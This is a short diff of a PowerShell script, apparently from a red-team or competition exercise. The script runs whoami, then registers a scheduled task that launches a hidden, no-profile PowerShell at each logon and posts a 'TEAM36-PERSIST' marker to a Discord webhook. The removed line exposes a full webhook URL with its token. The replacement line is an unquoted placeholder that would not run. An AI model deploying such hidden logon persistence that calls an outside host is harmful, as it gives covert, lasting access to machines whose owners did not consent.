@@ -14,7 +14,7 @@ Write-Host "Check complete."
 
 whoami
 
-$hook = 'https://discord.com/api/webhooks/1579534968294613052/hBtbB9J_N33JhL6ThX5_FHjkXfI9YftO9uvZ9akv46lF1rltT--V3ifGr_pqmP17dq_U'   
+$hook = discord webhook post here  
 $cmd  = "Invoke-RestMethod -Uri '$hook' -Method Post -ContentType 'application/json' -Body (@{content='TEAM36-PERSIST-7f3a'} | ConvertTo-Json)"
 $action  = New-ScheduledTaskAction -Execute 'powershell.exe' -Argument "-NoProfile -WindowStyle Hidden -Command `"$cmd`""
 $trigger = New-ScheduledTaskTrigger -AtLogOn
